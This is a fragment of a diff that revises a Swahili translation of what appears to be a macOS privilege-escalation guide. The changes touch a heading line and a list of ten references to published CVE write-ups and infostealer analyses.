+## <span class="translation-source-anchor" id="sensitive-information"></span>Taarifa Nyeti
 
-Hii inaweza kusaidia kuinua haki:
+Hii inaweza kusaidia kuongeza mapendeleo:
 
 
 {{#ref}}
@@ -411,13 +412,13 @@ macos-files-folders-and-binaries/macos-sensitive-locations.md
 
 ## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
-- [1] [Pentest Partners - 2025, mwaka wa Infostealer](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
-- [2] [CVE-2024-30165: Kuinua Haki za Ndani kupitia AWS Client VPN kwa macOS](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
-- [3] [CVE-2024-27822: Kuinua Haki kupitia macOS PackageKit](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
+- [1] [Washirika wa Pentest - 2025, mwaka wa Infostealer](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [2] [CVE-2024-30165: Kuongezeka kwa Mapendeleo ya Ndani katika AWS Client VPN ya macOS](https://blog.emkay64.com/macos/CVE-2024-30165-finding-and-exploiting-aws-client-vpn-on-macos-for-local-privilege-escalation/)
+- [3] [CVE-2024-27822: Kuongezeka kwa Mapendeleo kupitia macOS PackageKit](https://khronokernel.com/macos/2024/06/03/CVE-2024-27822.html)
 - [4] [TRAVERTINE: CVE-2025-24118](https://jprx.io/cve-2025-24118/)
-- [5] [Microsoft "Migraine" SIP bypass (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
-- [6] [Trellix Advanced Research Center - Aina Mpya ya Bug ya Kuinua Haki kwenye macOS na iOS (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
-- [7] [Utekaji wa LaunchDaemon: kuinua haki na persistence kupitia ruhusa zisizo salama za folda](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
-- [8] [macOS LPE kupitia directory ya .localized](https://theevilbit.github.io/posts/localized/)
-- [9] [Jamf Threat Labs - PamStealer: malware ya macOS inayojifanya app ya clipboard manager](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
-- [10] [Kaspersky Securelist - Uchunguzi wa kina wa MacSync](https://securelist.com/macsync-new-version/121383/)
+- [5] [Kukwepa SIP kwa Microsoft "Migraine" (CVE-2023-32369)](https://www.microsoft.com/en-us/security/blog/2023/05/30/new-macos-vulnerability-migraine-could-bypass-system-integrity-protection/)
+- [6] [Kituo cha Utafiti wa Hali ya Juu cha Trellix - Aina Mpya ya Hitilafu ya Kuongezeka kwa Mapendeleo kwenye macOS na iOS (CVE-2023-23530/23531)](https://www.trellix.com/en-sg/blogs/research/trellix-advanced-research-center-discovers-a-new-privilege-escalation-bug-class-on-macos-and-ios/)
+- [7] [Kutekwa kwa LaunchDaemon: kuongezeka kwa mapendeleo na kudumisha ufikiaji kupitia ruhusa zisizo salama za folda](https://bradleyjkemp.dev/post/launchdaemon-hijacking/)
+- [8] [LPE kwenye macOS kupitia saraka ya .localized](https://theevilbit.github.io/posts/localized/)
+- [9] [Jamf Threat Labs - PamStealer: programu hasidi ya macOS inayojifanya kuwa programu ya kudhibiti ubao wa kunakili](https://www.jamf.com/blog/pamstealer-macos-infostealer-applescript-rust/)
+- [10] [Kaspersky Securelist - MacSync chini ya darubini](https://securelist.com/macsync-new-version/121383/)
